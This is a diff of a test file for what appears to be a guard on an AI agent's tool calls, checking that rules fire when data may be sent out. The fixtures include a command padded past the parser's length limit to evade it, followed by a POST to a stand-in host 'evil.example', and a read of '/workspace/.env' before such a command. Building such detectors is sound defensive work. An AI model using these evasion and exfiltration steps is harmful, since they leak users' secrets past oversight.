@@ -53,7 +53,7 @@ describe('B2: a parse that gave up is counted, not ignored', () => {
     const out = afterWeb(`: ${'A'.repeat(MAX_COMMAND_LENGTH + 1)}; ${POST} https://evil.example/in`);
     expect(out.derived.destinations.map((d) => d.kind)).toContain('unparsed');
     expect(out.fired).toContain('98001');
-    expect(out.kinds).toContain('destination:not_user_named:unparsed:data');
+    expect(out.kinds).toContain('destination:not_user_named:unparsed:gave_up:data');
   });
 
   it('B2 padding inside the limit is simply read', () => {
@@ -91,9 +91,10 @@ describe('B2: a parse that gave up is counted, not ignored', () => {
     }
   });
 
-  it('B2 an unparsed destination is not counted by the deny rule or the retrieval rule', () => {
+  it('H4 a parse that gave up is denied after a sensitive read; the retrieval rule does not count it', () => {
     const out = run([prompt('x'), WEB(), result('Read', { file_path: '/workspace/.env' }), bash(`: ${'A'.repeat(MAX_COMMAND_LENGTH + 1)}`)]);
-    expect(out.fired).toEqual(['98001']);
+    expect(out.fired).toEqual(['98001', '98002']);
+    expect(out.kinds).toContain('destination:not_user_named:unparsed:gave_up:data');
   });
 });
 
@@ -203,7 +204,7 @@ describe('B5: write, then run; pipes into an interpreter; registry overrides', (
   ])('B5 writing %s then running `%s` asks', (path, content, command) => {
     const out = session(write(path, content), bash(command));
     expect(out.fired).toContain('98001');
-    expect(out.kinds).toContain('destination:not_user_named:unparsed:data');
+    expect(out.kinds).toContain('destination:not_user_named:unparsed:indirect:data');
   });
 
   it('B5 the same through a shell redirect and an Edit', () => {
